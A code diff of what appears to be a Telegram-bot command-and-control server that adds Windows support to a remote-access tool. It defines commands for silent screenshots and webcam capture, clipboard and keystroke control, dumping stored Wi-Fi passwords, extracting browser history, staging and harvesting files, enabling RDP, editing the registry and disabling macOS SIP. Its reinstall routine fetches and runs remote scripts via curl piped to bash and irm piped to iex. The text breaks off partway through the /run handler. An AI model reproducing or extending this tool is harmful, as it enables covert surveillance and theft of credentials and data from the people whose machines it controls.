@@ -72,6 +72,16 @@ function onlineStatus(device) {
   return age < 90_000 ? '🟢' : age < 300_000 ? '🟡' : '🔴';
 }
 
+function osBadge(device) {
+  return device.os === 'windows' ? '🪟' : '🍎';
+}
+
+function resolveCmdForDevice(cmdSpec, device) {
+  if (typeof cmdSpec === 'string') return cmdSpec;
+  const osKey = device?.os === 'windows' ? 'windows' : 'darwin';
+  return cmdSpec[osKey] ?? cmdSpec.darwin ?? cmdSpec.windows ?? '';
+}
+
 // ─── Telegram Bot (Telegraf) ──────────────────────────────────────────────────
 const bot = new Telegraf(TELEGRAM_TOKEN);
 
@@ -93,112 +103,41 @@ bot.command('start', (ctx) => {
 bot.command('help', (ctx) => {
   if (!isAuthorized(ctx)) return;
   reply(ctx.chat.id,
-    `*Commands*\n\n` +
-    `*Run raw shell:*\n` +
-    `\`/run <cmd>\` – broadcast to all Macs\n` +
-    `\`/run @<hostname> <cmd>\` – target one Mac\n\n` +
-    `*System info:*\n` +
-    `\`/sysinfo\` – hardware & OS overview\n` +
-    `\`/uptime\` – uptime & macOS version\n` +
-    `\`/procs\` – top CPU processes\n` +
-    `\`/disk\` – disk usage\n` +
-    `\`/battery\` – battery status\n` +
-    `\`/frontapp\` – currently focused app\n` +
-    `\`/idle\` – seconds since last user input\n` +
-    `\`/env\` – environment variables\n` +
-    `\`/crontabs\` – scheduled cron jobs\n\n` +
-    `*Screen & camera:*\n` +
-    `\`/screenshot\` – silent screenshot (all Macs)\n` +
-    `\`/screenshotwindow [@host] <name>\` – screenshot a specific window\n` +
-    `\`/activewindow\` – frontmost window title + owner\n` +
-    `\`/record [@host] [seconds]\` – screen record (default 10 s)\n` +
-    `\`/webcam\` – silent webcam frame (all Macs)\n` +
-    `\`/windows\` – list open windows\n` +
-    `\`/lock\` – lock screen\n` +
-    `\`/sleep\` – sleep\n` +
-    `\`/darkmode\` – toggle dark mode\n\n` +
-    `*Clipboard:*\n` +
-    `\`/clip\` – get clipboard contents\n\n` +
-    `*Audio:*\n` +
-    `\`/volume\` – get output volume\n` +
-    `\`/mute\` – mute output\n` +
-    `\`/unmute\` – unmute output\n\n` +
-    `*Network:*\n` +
-    `\`/netstat\` – established connections\n` +
-    `\`/listening\` – listening ports\n` +
-    `\`/wifi\` – current Wi-Fi info\n` +
-    `\`/wifiscan\` – nearby networks\n` +
-    `\`/publicip\` – public IP address\n` +
-    `\`/arp\` – ARP table\n` +
-    `\`/routes\` – routing table\n` +
-    `\`/dns\` – DNS servers\n\n` +
-    `*Files:*\n` +
-    `\`/downloads\` – list ~/Downloads\n` +
-    `\`/recentfiles\` – recently modified files\n\n` +
-    `*Browser history:*\n` +
-    `\`/chromehistory\` – last 20 Chrome URLs\n` +
-    `\`/safarihistory\` – last 20 Safari URLs\n\n` +
-    `*Security:*\n` +
-    `\`/launchagents\` – persistence entries\n` +
-    `\`/firewall\` – firewall status\n` +
-    `\`/gatekeeper\` – Gatekeeper status\n` +
-    `\`/sip\` – SIP status\n` +
-    `\`/disablesip\` – disable SIP via NVRAM (Intel only, needs /restart)\n` +
-    `\`/enablesip\` – re-enable SIP via NVRAM (Intel only, needs /restart)\n` +
-    `\`/tcc\` – TCC database recon (privacy permissions)\n` +
-    `\`/tcctest\` – TCC live access test\n` +
-    `\`/tcccheck [@host] <service>\` – check one TCC service\n` +
-    `\`/tccdbpaths\` – show TCC database paths\n` +
-    `\`/tccprovision\` – write TCC grants for agent binary (run as root)\n\n` +
-    `*Power:*\n` +
-    `\`/restart\` – restart\n` +
-    `\`/shutdown\` – shutdown\n\n` +
-    `*Sleep / wake:*\n` +
-    `\`/powersettings\` – show all pmset settings\n` +
-    `\`/lastwake\` – recent wake/sleep events\n` +
-    `\`/wakeschedule\` – list scheduled wakes\n` +
-    `\`/cancelwake\` – cancel all scheduled wakes\n` +
-    `\`/enablepowernap\` – wake for network during sleep\n` +
-    `\`/enablewol\` – enable Wake on LAN\n` +
-    `\`/setwake [@host] MM/DD/YY HH:MM:SS\` – schedule one-time wake\n` +
-    `\`/stayawake [@host] <seconds>\` – prevent sleep for N seconds\n\n` +
-    `*Devices:*\n` +
-    `\`/devices\` – list all Macs with status\n` +
-    `\`/forget @<hostname>\` – remove a device\n\n` +
-    `*Config (bot server):*\n` +
-    `\`/config\` – show current config\n` +
-    `\`/setserver <url>\` – update bot server URL\n` +
-    `\`/setsecret <secret>\` – update agent secret\n\n` +
-    `*Releases (agent self-update):*\n` +
-    `\`/release\` – show published release\n` +
-    `\`/setrelease <ver> <arm64-url> [amd64-url] [arm64-sha256] [amd64-sha256]\`\n` +
-    `\`/update [@hostname]\` – force immediate update check\n` +
-    `\`/reinstall [@hostname] <gh-token>\` – full fresh reinstall of daemon\n\n` +
-    `*Processes (mackit):*\n` +
-    `\`/pid [@host] <name>\` – get PID for a process name\n` +
-    `\`/entitlements [@host] <pid|path>\` – dump entitlements\n` +
-    `\`/kill [@host] <pid>\` – kill a process by PID\n` +
-    `\`/isrunning [@host] <name>\` – check if process is running\n\n` +
-    `*Accessibility (mackit):*\n` +
-    `\`/axenabled\` – check if Accessibility is enabled\n` +
-    `\`/axattr [@host] <app> <attr>\` – get AX attribute\n` +
-    `\`/axchildren [@host] <app>\` – list AX children\n` +
-    `\`/axdescribe [@host] <path>\` – describe AX element\n` +
-    `\`/axfocus [@host] <app> <path>\` – focus AX element\n\n` +
-    `*Scripting (mackit):*\n` +
-    `\`/notify [@host] <title> | <msg>\` – send macOS notification\n` +
-    `\`/dialog [@host] <message>\` – show dialog on Mac\n` +
-    `\`/keystroke [@host] <key> [mods]\` – send keystroke\n` +
-    `\`/keycode [@host] <code> [mods]\` – send key code\n` +
-    `\`/logwatch [@host] <proc> <secs>\` – watch process logs\n` +
-    `\`/script [@host] <applescript>\` – run AppleScript inline\n\n` +
-    `*Filesystem (mackit):*\n` +
-    `\`/fsstage\` – stage files for harvest\n` +
-    `\`/fsharvest\` – harvest staged files\n` +
-    `\`/fsclean\` – clean staged files\n\n` +
-    `*Queue:*\n` +
-    `\`/status\` – pending command counts\n` +
-    `\`/clear\` – clear all queues`
+    `*Commands* _(target @host, @windows, or @mac)_\n\n` +
+    `*Run shell:*\n` +
+    `\`/run [@target] <cmd>\` – bash (Mac) / PowerShell (Win)\n` +
+    `\`/cmd [@target] <cmd>\` – cmd.exe (Windows)\n` +
+    `\`/asuser [@target] <cmd>\` – run in active desktop session\n\n` +
+    `*System & hardware:*\n` +
+    `\`/sysinfo\` \`/hardware\` \`/uptime\` \`/procs\` \`/disk\` \`/battery\`\n` +
+    `\`/frontapp\` \`/idle\` \`/env\` \`/crontabs\` \`/selfstatus\`\n\n` +
+    `*Screen, windows & camera:*\n` +
+    `\`/screenshot\` \`/screenshotwindow [@host] <name>\`\n` +
+    `\`/activewindow\` \`/windows\` \`/monitors\`\n` +
+    `\`/focuswin\` \`/minwin\` \`/maxwin\` \`/closewin\`\n` +
+    `\`/record [@host] [s]\` \`/webcam\` \`/displayoff\` \`/displayon\`\n` +
+    `\`/lock\` \`/sleep\` \`/hibernate\` \`/darkmode\`\n\n` +
+    `*Clipboard, audio & UI:*\n` +
+    `\`/clip\` \`/volume [0-100]\` \`/mute\` \`/unmute\`\n` +
+    `\`/notify [@host] <title> | <msg>\` \`/dialog [@host] <msg>\`\n` +
+    `\`/say [@host] <text>\` \`/keystroke\` \`/mouse [@host] <x> <y> [act]\`\n\n` +
+    `*Network & LAN:*\n` +
+    `\`/netstat\` \`/listening\` \`/wifi\` \`/wifiscan\` \`/wifipasswords\`\n` +
+    `\`/publicip\` \`/arp\` \`/routes\` \`/dns\`\n` +
+    `\`/lanscan [@host] [subnet]\` \`/portcheck [@host] <ip> [ports]\`\n` +
+    `\`/wol [@host] <mac>\`\n\n` +
+    `*Windows power & recon:*\n` +
+    `\`/services [@host] [q]\` \`/svcstart\` \`/svcstop\` \`/svcrestart\`\n` +
+    `\`/startup\` \`/privileges\` \`/usb\` \`/apps\` \`/events [@host] [log] [n]\`\n` +
+    `\`/rdp\` \`/rdpenable\` \`/rdpsessions\` \`/winget [@host] <args>\`\n` +
+    `\`/regget [@host] <path> [name]\` \`/regset\` \`/regdel\`\n\n` +
+    `*Files & browsers:*\n` +
+    `\`/downloads\` \`/recentfiles\` \`/findfile [@host] <pat>\` \`/tail [@host] <path> [n]\`\n` +
+    `\`/zip [@host] <path>\` \`/chromehistory\` \`/safarihistory\`\n` +
+    `\`/fsstage\` \`/fsharvest\` \`/fsclean\`\n\n` +
+    `*Devices & config:*\n` +
+    `\`/devices\` \`/forget @host\` \`/status\` \`/clear\`\n` +
+    `\`/config\` \`/setserver\` \`/setsecret\` \`/release\` \`/update\` \`/reinstall\``
   );
 });
 
@@ -212,12 +151,13 @@ bot.command('devices', async (ctx) => {
     const lines = devices.map((d) => {
       const q = (deviceQueues[d.deviceId] ?? []).length;
       const last = new Date(d.lastSeen).toLocaleString();
+      const osName = d.os || 'darwin';
       return (
-        `${onlineStatus(d)} *${d.hostname}* (${d.arch})\n` +
+        `${onlineStatus(d)} ${osBadge(d)} *${d.hostname}* (${osName}/${d.arch} v${d.agentVersion ?? '?'})\n` +
         `  ID: \`${d.deviceId.slice(0, 8)}\`  Queue: ${q}  Last seen: ${last}`
       );
     });
-    reply(chatId, `*Registered Macs (${devices.length}):*\n\n${lines.join('\n\n')}`);
+    reply(chatId, `*Registered Devices (${devices.length}):*\n\n${lines.join('\n\n')}`);
   } catch (e) {
     reply(chatId, `Error: ${e.message}`);
   }
@@ -323,8 +263,10 @@ bot.command('release', async (ctx) => {
     if (!rel.version) return reply(ctx.chat.id, 'No release published yet. Use /setrelease.');
     reply(ctx.chat.id,
       `*Current release:* \`${rel.version}\`\n` +
-      `arm64: \`${rel.arm64Url || '(not set)'}\`\n` +
-      `amd64: \`${rel.amd64Url || '(not set)'}\`\n` +
+      `🍎 arm64: \`${rel.arm64Url || '(not set)'}\`\n` +
+      `🍎 amd64: \`${rel.amd64Url || '(not set)'}\`\n` +
+      `🪟 win-amd64: \`${rel.winAmd64Url || '(not set)'}\`\n` +
+      `🪟 win-arm64: \`${rel.winArm64Url || '(not set)'}\`\n` +
       `Published: ${rel.publishedAt ?? 'unknown'}`
     );
   } catch (e) {
@@ -353,7 +295,7 @@ bot.command('status', async (ctx) => {
   if (!isAuthorized(ctx)) return;
   const devices = await getDevices();
   const lines = devices.map(
-    (d) => `${onlineStatus(d)} *${d.hostname}*: ${(deviceQueues[d.deviceId] ?? []).length} pending`
+    (d) => `${onlineStatus(d)} ${osBadge(d)} *${d.hostname}*: ${(deviceQueues[d.deviceId] ?? []).length} pending`
   );
   reply(ctx.chat.id,
     `*Queue status*\n${lines.join('\n') || 'No devices'}\n\nResults buffered: ${Object.keys(resultStore).length}`
@@ -367,58 +309,219 @@ bot.command('clear', (ctx) => {
   reply(ctx.chat.id, '✅ All queues cleared.');
 });
 
-// ── Built-in shortcut commands (broadcast to all) ─────────────────────────────
+// ── Built-in shortcut commands (OS-aware, broadcast or @target) ────────────────
 const SHORTCUTS = {
   // System info
-  '/sysinfo':       { cmd: 'system_profiler SPHardwareDataType SPSoftwareDataType 2>/dev/null' },
-  '/uptime':        { cmd: 'uptime && sw_vers' },
-  '/procs':         { cmd: '__mackit__:procs' },
-  '/disk':          { cmd: 'df -h' },
-  '/battery':       { cmd: 'pmset -g batt' },
-  '/frontapp':      { cmd: `osascript -e 'tell application "System Events" to get name of first application process whose frontmost is true'` },
-  '/idle':          { cmd: `ioreg -c IOHIDSystem | awk '/HIDIdleTime/ {print int($NF/1000000000)" seconds idle"; exit}'` },
-  '/env':           { cmd: 'printenv | sort' },
-  '/crontabs':      { cmd: 'crontab -l 2>/dev/null; ls /etc/cron* 2>/dev/null' },
+  '/sysinfo': {
+    darwin:  'system_profiler SPHardwareDataType SPSoftwareDataType 2>/dev/null',
+    windows: '__winkit__:sysinfo',
+  },
+  '/hardware': {
+    darwin:  'system_profiler SPHardwareDataType SPStorageDataType SPDisplaysDataType 2>/dev/null',
+    windows: '__winkit__:hardware',
+  },
+  '/uptime': {
+    darwin:  'uptime && sw_vers',
+    windows: '$os=Get-CimInstance Win32_OperatingSystem; "Boot: $($os.LastBootUpTime) | Uptime: $((Get-Date)-$os.LastBootUpTime) | $($os.Caption) Build $($os.BuildNumber)"',
+  },
+  '/procs': {
+    darwin:  '__mackit__:procs',
+    windows: '__winkit__:procs',
+  },
+  '/disk': {
+    darwin:  'df -h',
+    windows: 'Get-PSDrive -PSProvider FileSystem | Select-Object Name,@{N="UsedGB";E={[math]::Round($_.Used/1GB,2)}},@{N="FreeGB";E={[math]::Round($_.Free/1GB,2)}} | Format-Table -AutoSize',
+  },
+  '/battery': {
+    darwin:  'pmset -g batt',
+    windows: 'Get-CimInstance Win32_Battery | Select-Object Name,EstimatedChargeRemaining,BatteryStatus,EstimatedRunTime | Format-List',
+  },
+  '/frontapp': {
+    darwin:  `osascript -e 'tell application "System Events" to get name of first application process whose frontmost is true'`,
+    windows: '__winkit__:frontapp',
+  },
+  '/idle': {
+    darwin:  `ioreg -c IOHIDSystem | awk '/HIDIdleTime/ {print int($NF/1000000000)" seconds idle"; exit}'`,
+    windows: '__winkit__:idle',
+  },
+  '/env': {
+    darwin:  'printenv | sort',
+    windows: 'Get-ChildItem Env: | Sort-Object Name | Format-Table -AutoSize | Out-String -Width 160',
+  },
+  '/crontabs': {
+    darwin:  'crontab -l 2>/dev/null; ls /etc/cron* 2>/dev/null',
+    windows: 'Get-ScheduledTask | Where-Object {$_.State -ne "Disabled"} | Select-Object TaskName,State,TaskPath | Format-Table -AutoSize | Out-String -Width 160',
+  },
+  '/selfstatus': {
+    darwin:  'ps -p $$ -o pid,ppid,user,%cpu,%mem,etime,comm',
+    windows: '__winkit__:self-status',
+  },
 
   // Screen & camera
-  '/screenshot':    { cmd: '__mackit__:screenshot', type: 'screenshot' },
-  '/webcam':        { cmd: 'ffmpeg -f avfoundation -video_size 1280x720 -framerate 30 -i "0" -frames:v 1 -y /tmp/_wc.jpg 2>/dev/null && base64 /tmp/_wc.jpg && rm -f /tmp/_wc.jpg', type: 'screenshot' },
-  '/windows':       { cmd: '__mackit__:windows' },
-  '/activewindow':  { cmd: '__mackit__:activewindow' },
-  '/lock':          { cmd: `osascript -e 'tell application "System Events" to keystroke "q" using {command down, control down}'` },
-  '/sleep':         { cmd: 'pmset sleepnow' },
-  '/darkmode':      { cmd: `osascript -e 'tell app "System Events" to tell appearance preferences to set dark mode to not dark mode'` },
+  '/screenshot': {
+    darwin:  '__mackit__:screenshot',
+    windows: '__winkit__:screenshot',
+    type:    'screenshot',
+  },
+  '/webcam': {
+    darwin:  'ffmpeg -f avfoundation -video_size 1280x720 -framerate 30 -i "0" -frames:v 1 -y /tmp/_wc.jpg 2>/dev/null && base64 /tmp/_wc.jpg && rm -f /tmp/_wc.jpg',
+    windows: '__winkit__:webcam',
+    type:    'screenshot',
+  },
+  '/windows': {
+    darwin:  '__mackit__:windows',
+    windows: '__winkit__:windows',
+  },
+  '/activewindow': {
+    darwin:  '__mackit__:activewindow',
+    windows: '__winkit__:activewindow',
+  },
+  '/monitors': {
+    darwin:  'system_profiler SPDisplaysDataType 2>/dev/null',
+    windows: '__winkit__:monitors',
+  },
+  '/displayoff': {
+    darwin:  'pmset displaysleepnow',
+    windows: '__winkit__:display-off',
+  },
+  '/displayon': {
+    darwin:  'caffeinate -u -t 2',
+    windows: '__winkit__:display-on',
+  },
+  '/lock': {
+    darwin:  `osascript -e 'tell application "System Events" to keystroke "q" using {command down, control down}'`,
+    windows: '__winkit__:lock',
+  },
+  '/sleep': {
+    darwin:  'pmset sleepnow',
+    windows: '__winkit__:sleep',
+  },
+  '/hibernate': {
+    darwin:  'pmset sleepnow',
+    windows: '__winkit__:hibernate',
+  },
+  '/darkmode': {
+    darwin:  `osascript -e 'tell app "System Events" to tell appearance preferences to set dark mode to not dark mode'`,
+    windows: '__winkit__:darkmode',
+  },
 
   // Clipboard
-  '/clip':          { cmd: 'pbpaste' },
+  '/clip': {
+    darwin:  'pbpaste',
+    windows: '__winkit__:clip',
+  },
 
   // Audio
-  '/volume':        { cmd: `osascript -e 'output volume of (get volume settings)'` },
-  '/mute':          { cmd: `osascript -e 'set volume with output muted'` },
-  '/unmute':        { cmd: `osascript -e 'set volume without output muted'` },
+  '/volume': {
+    darwin:  `osascript -e 'output volume of (get volume settings)'`,
+    windows: '__winkit__:volume',
+  },
+  '/mute': {
+    darwin:  `osascript -e 'set volume with output muted'`,
+    windows: '__winkit__:mute',
+  },
+  '/unmute': {
+    darwin:  `osascript -e 'set volume without output muted'`,
+    windows: '__winkit__:unmute',
+  },
 
   // Network
-  '/netstat':       { cmd: 'lsof -i -n -P | grep ESTABLISHED' },
-  '/listening':     { cmd: 'lsof -iTCP -sTCP:LISTEN -n -P' },
-  '/wifi':          { cmd: '/System/Library/PrivateFrameworks/Apple80211.framework/Versions/Current/Resources/airport -I' },
-  '/wifiscan':      { cmd: '/System/Library/PrivateFrameworks/Apple80211.framework/Versions/Current/Resources/airport -s' },
-  '/publicip':      { cmd: 'curl -s https://api.ipify.org' },
-  '/arp':           { cmd: 'arp -a' },
-  '/routes':        { cmd: 'netstat -rn' },
-  '/dns':           { cmd: 'scutil --dns | grep nameserver | sort -u' },
+  '/netstat': {
+    darwin:  'lsof -i -n -P | grep ESTABLISHED',
+    windows: 'Get-NetTCPConnection -State Established | Select-Object LocalAddress,LocalPort,RemoteAddress,RemotePort,OwningProcess | Format-Table -AutoSize | Out-String -Width 160',
+  },
+  '/listening': {
+    darwin:  'lsof -iTCP -sTCP:LISTEN -n -P',
+    windows: 'Get-NetTCPConnection -State Listen | Select-Object LocalAddress,LocalPort,OwningProcess,@{N="Proc";E={(Get-Process -Id $_.OwningProcess -ErrorAction SilentlyContinue).ProcessName}} | Sort-Object LocalPort | Format-Table -AutoSize',
+  },
+  '/wifi': {
+    darwin:  '/System/Library/PrivateFrameworks/Apple80211.framework/Versions/Current/Resources/airport -I',
+    windows: 'netsh wlan show interfaces',
+  },
+  '/wifiscan': {
+    darwin:  '/System/Library/PrivateFrameworks/Apple80211.framework/Versions/Current/Resources/airport -s',
+    windows: 'netsh wlan show networks mode=bssid',
+  },
+  '/wifipasswords': {
+    darwin:  'security find-generic-password -ga "$(networksetup -getairportnetwork en0 | sed "s/Current Wi-Fi Network: //")" 2>&1',
+    windows: '__winkit__:wifipasswords',
+  },
+  '/publicip': {
+    darwin:  'curl -s https://api.ipify.org',
+    windows: '(Invoke-RestMethod -Uri https://api.ipify.org)',
+  },
+  '/arp': {
+    darwin:  'arp -a',
+    windows: 'arp -a',
+  },
+  '/routes': {
+    darwin:  'netstat -rn',
+    windows: 'Get-NetRoute -AddressFamily IPv4 | Sort-Object RouteMetric | Select-Object -First 30 DestinationPrefix,NextHop,InterfaceAlias,RouteMetric | Format-Table -AutoSize',
+  },
+  '/dns': {
+    darwin:  'scutil --dns | grep nameserver | sort -u',
+    windows: 'Get-DnsClientServerAddress -AddressFamily IPv4 | Where-Object {$_.ServerAddresses} | Format-Table -AutoSize',
+  },
 
-  // Files
-  '/downloads':     { cmd: 'ls -lah ~/Downloads/ | head -40' },
-  '/recentfiles':   { cmd: `find ~ -not -path '*/.*' -maxdepth 5 -type f -newer /tmp 2>/dev/null | head -25` },
+  // Files & browsers
+  '/downloads': {
+    darwin:  'ls -lah ~/Downloads/ | head -40',
+    windows: '$u=(Get-CimInstance Win32_ComputerSystem).UserName -replace "^.*\\\\",""; Get-ChildItem "C:\\Users\\$u\\Downloads" -ErrorAction SilentlyContinue | Select-Object -First 40 Mode,Length,LastWriteTime,Name | Format-Table -AutoSize',
+  },
+  '/recentfiles': {
+    darwin:  `find ~ -not -path '*/.*' -maxdepth 5 -type f -newer /tmp 2>/dev/null | head -25`,
+    windows: '$u=(Get-CimInstance Win32_ComputerSystem).UserName -replace "^.*\\\\",""; Get-ChildItem "C:\\Users\\$u" -File -Recurse -Depth 3 -ErrorAction SilentlyContinue | Sort-Object LastWriteTime -Descending | Select-Object -First 25 LastWriteTime,Length,FullName | Format-Table -AutoSize',
+  },
+  '/chromehistory': {
+    darwin:  `sqlite3 ~/Library/Application\\ Support/Google/Chrome/Default/History 'SELECT datetime(last_visit_time/1000000-11644473600,"unixepoch","localtime"),title,url FROM urls ORDER BY last_visit_time DESC LIMIT 20;' 2>/dev/null`,
+    windows: '__winkit__:browser-history',
+  },
+  '/safarihistory': {
+    darwin:  `sqlite3 ~/Library/Safari/History.db 'SELECT datetime(visit_time+978307200,"unixepoch","localtime"),title,url FROM history_items JOIN history_visits ON history_items.id=history_visits.history_item ORDER BY visit_time DESC LIMIT 20;' 2>/dev/null`,
+    windows: '__winkit__:browser-history',
+  },
 
-  // Browser history
-  '/chromehistory': { cmd: `sqlite3 ~/Library/Application\\ Support/Google/Chrome/Default/History 'SELECT datetime(last_visit_time/1000000-11644473600,"unixepoch","localtime"),title,url FROM urls ORDER BY last_visit_time DESC LIMIT 20;' 2>/dev/null` },
-  '/safarihistory': { cmd: `sqlite3 ~/Library/Safari/History.db 'SELECT datetime(visit_time+978307200,"unixepoch","localtime"),title,url FROM history_items JOIN history_visits ON history_items.id=history_visits.history_item ORDER BY visit_time DESC LIMIT 20;' 2>/dev/null` },
-
-  // Security / persistence
-  '/launchagents':  { cmd: 'ls -la ~/Library/LaunchAgents/ 2>/dev/null; ls -la /Library/LaunchAgents/ 2>/dev/null; ls -la /Library/LaunchDaemons/ 2>/dev/null' },
-  '/firewall':      { cmd: '/usr/libexec/ApplicationFirewall/socketfilterfw --getglobalstate' },
-  '/gatekeeper':    { cmd: 'spctl --status' },
+  // Security / persistence / Windows recon
+  '/launchagents': {
+    darwin:  'ls -la ~/Library/LaunchAgents/ 2>/dev/null; ls -la /Library/LaunchAgents/ 2>/dev/null; ls -la /Library/LaunchDaemons/ 2>/dev/null',
+    windows: '__winkit__:startup',
+  },
+  '/startup': {
+    darwin:  'ls -la ~/Library/LaunchAgents/ /Library/LaunchAgents/ /Library/LaunchDaemons/ 2>/dev/null',
+    windows: '__winkit__:startup',
+  },
+  '/privileges': {
+    darwin:  'id && whoami',
+    windows: '__winkit__:privileges',
+  },
+  '/usb': {
+    darwin:  'system_profiler SPUSBDataType 2>/dev/null',
+    windows: '__winkit__:usb-history',
+  },
+  '/apps': {
+    darwin:  'ls /Applications',
+    windows: '__winkit__:installed-apps',
+  },
+  '/rdp': {
+    darwin:  'echo "RDP is Windows-only"',
+    windows: '__winkit__:rdp-status',
+  },
+  '/rdpenable': {
+    darwin:  'echo "RDP is Windows-only"',
+    windows: '__winkit__:rdp-enable',
+  },
+  '/rdpsessions': {
+    darwin:  'who',
+    windows: '__winkit__:rdp-sessions',
+  },
+  '/firewall': {
+    darwin:  '/usr/libexec/ApplicationFirewall/socketfilterfw --getglobalstate',
+    windows: 'Get-NetFirewallProfile | Select-Object Name,Enabled,DefaultInboundAction,DefaultOutboundAction | Format-Table -AutoSize',
+  },
+  '/gatekeeper': {
+    darwin:  'spctl --status',
+    windows: 'Get-MpComputerStatus | Select-Object AMServiceEnabled,AntivirusEnabled,RealTimeProtectionEnabled,IoavProtectionEnabled | Format-List',
+  },
   '/sip':           { cmd: 'csrutil status' },
   '/disablesip':    { cmd: '[[ "$(uname -m)" == "x86_64" ]] && nvram csr-active-config=%77%00%00%00 && echo "\u2713 SIP disabled in NVRAM. Run /restart to apply." || echo "\u26a0\ufe0f Apple Silicon — SIP can only be disabled via Recovery Mode (hold power button)."' },
   '/enablesip':     { cmd: '[[ "$(uname -m)" == "x86_64" ]] && nvram csr-active-config=%00%00%00%00 && echo "\u2713 SIP re-enabled in NVRAM. Run /restart to apply." || echo "\u26a0\ufe0f Apple Silicon — SIP can only be re-enabled via Recovery Mode (hold power button)."' },
@@ -428,13 +531,28 @@ const SHORTCUTS = {
   '/tccprovision':  { cmd: '__mackit__:tcc-provision' },
 
   // Power
-  '/restart':       { cmd: 'shutdown -r now' },
-  '/shutdown':      { cmd: 'shutdown -h now' },
+  '/restart': {
+    darwin:  'shutdown -r now',
+    windows: 'Restart-Computer -Force',
+  },
+  '/shutdown': {
+    darwin:  'shutdown -h now',
+    windows: 'Stop-Computer -Force',
+  },
 
   // Sleep / wake persistence
-  '/powersettings': { cmd: 'pmset -g' },
-  '/lastwake':      { cmd: 'pmset -g log | grep -E "Wake|Sleep" | tail -20' },
-  '/wakeschedule':  { cmd: 'pmset -g sched' },
+  '/powersettings': {
+    darwin:  'pmset -g',
+    windows: 'powercfg /query',
+  },
+  '/lastwake': {
+    darwin:  'pmset -g log | grep -E "Wake|Sleep" | tail -20',
+    windows: 'powercfg /lastwake',
+  },
+  '/wakeschedule': {
+    darwin:  'pmset -g sched',
+    windows: 'powercfg /waketimers',
+  },
   '/cancelwake':    { cmd: 'pmset schedule cancelall' },
   '/enablepowernap':{ cmd: 'pmset -a powernap 1' },
   '/enablewol':     { cmd: 'pmset -a womp 1' },
@@ -442,16 +560,27 @@ const SHORTCUTS = {
   // Accessibility (mackit)
   '/axenabled':     { cmd: '__mackit__:ax-enabled' },
 
-  // Filesystem (mackit)
-  '/fsstage':       { cmd: '__mackit__:fs-stage' },
-  '/fsharvest':     { cmd: '__mackit__:fs-harvest' },
-  '/fsclean':       { cmd: '__mackit__:fs-clean' },
+  // Filesystem (mackit + winkit)
+  '/fsstage': {
+    darwin:  '__mackit__:fs-stage',
+    windows: '__winkit__:fs-stage',
+  },
+  '/fsharvest': {
+    darwin:  '__mackit__:fs-harvest',
+    windows: '__winkit__:fs-harvest',
+  },
+  '/fsclean': {
+    darwin:  '__mackit__:fs-clean',
+    windows: '__winkit__:fs-clean',
+  },
 };
 
-Object.entries(SHORTCUTS).forEach(([trigger, { cmd, type }]) => {
-  bot.hears(new RegExp(`^\\${trigger}$`), async (ctx) => {
+Object.entries(SHORTCUTS).forEach(([trigger, spec]) => {
+  const cmdSpec = spec.cmd ? spec.cmd : spec;
+  bot.hears(new RegExp(`^\\${trigger}(?: @([\\w.-]+))?$`), async (ctx) => {
     if (!isAuthorized(ctx)) return;
-    await broadcast(ctx.chat.id, cmd, trigger, type);
+    const target = ctx.match[1];
+    await dispatchTarget(ctx.chat.id, target, cmdSpec, trigger, spec.type);
   });
 });
 
@@ -461,358 +590,393 @@ bot.hears(/^\/reinstall(?: @?([\w.-]+))? (\S+)$/, async (ctx) => {
   const target  = ctx.match[1];
   const ghToken = ctx.match[2].trim();
   const chatId  = ctx.chat.id;
-  // Downloads install.sh from the private repo using the token, then runs it
-  // non-interactively (GH_TOKEN in env skips the interactive prompt).
-  const cmd = [
+  const macCmd = [
     `curl -fsSL`,
     `-H "Authorization: token ${ghToken}"`,
     `https://raw.githubusercontent.com/chocolaid/mymac/main/install.sh`,
     `| GH_TOKEN=${ghToken} bash`,
   ].join(' ');
-  if (target) {
-    const device = await resolveDevice(target);
-    if (!device) return reply(chatId, `Device \`${target}\` not found. See /devices.`);
-    reply(chatId, `🔄 Reinstalling agent on *${device.hostname}*…`);
-    enqueue(chatId, device.deviceId, device.hostname, cmd);
-  } else {
-    const devices = await getDevices();
-    if (!devices.length) return reply(chatId, 'No devices registered yet.');
-    reply(chatId, `🔄 Reinstalling agent on *${devices.length}* Mac(s)…`);
-    for (const d of devices) enqueue(chatId, d.deviceId, d.hostname, cmd);
-  }
+  const winCmd = `$env:GH_TOKEN='${ghToken}'; irm '${CONFIG_SERVER_URL}/api/install-win?token=${ADMIN_TOKEN}&ghToken=${ghToken}' | iex`;
+  await dispatchTarget(chatId, target, { darwin: macCmd, windows: winCmd }, '/reinstall');
 });
 
 // /setwake [@hostname] MM/DD/YY HH:MM:SS  – schedule a one-time wake
 bot.hears(/^\/setwake(?: @?([\w.-]+))? (\d{2}\/\d{2}\/\d{2} \d{2}:\d{2}:\d{2})$/, async (ctx) => {
   if (!isAuthorized(ctx)) return;
-  const target   = ctx.match[1];
-  const dateStr  = ctx.match[2].trim();
-  const cmd      = `pmset schedule wakeorpoweron "${dateStr}"`;
-  const chatId   = ctx.chat.id;
-  if (target) {
-    const device = await resolveDevice(target);
-    if (!device) return reply(chatId, `Device \`${target}\` not found. See /devices.`);
-    enqueue(chatId, device.deviceId, device.hostname, cmd);
-  } else {
-    await broadcast(chatId, cmd, `/setwake ${dateStr}`);
-  }
+  const target  = ctx.match[1];
+  const dateStr = ctx.match[2].trim();
+  const cmd     = `pmset schedule wakeorpoweron "${dateStr}"`;
+  await dispatchTarget(ctx.chat.id, target, cmd, `/setwake ${dateStr}`);
 });
 
-// /stayawake [@hostname] <seconds>  – caffeinate for N seconds
+// /stayawake [@hostname] <seconds>  – prevent sleep for N seconds
 bot.hears(/^\/stayawake(?: @?([\w.-]+))?(?: (\d+))?$/, async (ctx) => {
   if (!isAuthorized(ctx)) return;
   const target = ctx.match[1];
   const secs   = parseInt(ctx.match[2] ?? '3600');
-  const cmd    = `caffeinate -t ${secs} &`;
-  const chatId = ctx.chat.id;
-  if (target) {
-    const device = await resolveDevice(target);
-    if (!device) return reply(chatId, `Device \`${target}\` not found. See /devices.`);
-    enqueue(chatId, device.deviceId, device.hostname, cmd);
-  } else {
-    await broadcast(chatId, cmd, `/stayawake ${secs}s`);
-  }
+  await dispatchTarget(
+    ctx.chat.id,
+    target,
+    { darwin: `caffeinate -t ${secs} &`, windows: `__winkit__:stayawake ${secs}` },
+    `/stayawake ${secs}s`
+  );
 });
 
-// /run [@hostname] <cmd>
+// /run [@hostname|@windows|@mac] <cmd>
 bot.hears(/^\/run(?: @([\w.-]+))? ([\s\S]+)$/, async (ctx) => {
   if (!isAuthorized(ctx)) return;
   const target = ctx.match[1];
   const cmd    = ctx.match[2].trim();
